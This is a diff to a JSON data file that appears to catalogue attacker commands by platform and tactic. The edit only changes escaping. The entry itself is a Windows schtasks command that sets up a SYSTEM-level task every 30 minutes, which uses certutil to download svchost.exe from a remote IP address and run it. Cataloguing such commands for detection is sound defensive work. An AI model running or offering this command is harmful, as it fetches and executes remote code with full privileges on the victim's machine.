@@ -113,7 +113,7 @@
   {
    "kind": "command",
    "platform": "windows",
-   "raw": "schtasks /create /RL HIGHEST /RU \"NT AUTHORITY\\SYSTEM\" /sc minute /mo 30 /tn \"schdsWin\" /tr \"cmd.exe /C certutil.exe -urlcache -f http://192.169.6.122:6770/svchost.exe %systemdrive%\\\\Windows\\\\Temp\\\\svchost.exe & %systemdrive%\\\\Windows\\\\Temp\\\\svchost.exe\"",
+   "raw": "schtasks /create /RL HIGHEST /RU \"NT AUTHORITY\\SYSTEM\" /sc minute /mo 30 /tn \"schdsWin\" /tr \"cmd.exe /C certutil.exe -urlcache -f http://192.169.6.122:6770/svchost.exe %systemdrive%\\\\Windows\\Temp\\svchost.exe & %systemdrive%\\\\Windows\\Temp\\svchost.exe\"",
    "program": "schtasks.exe",
    "section": "Privilege Escalation"
   },
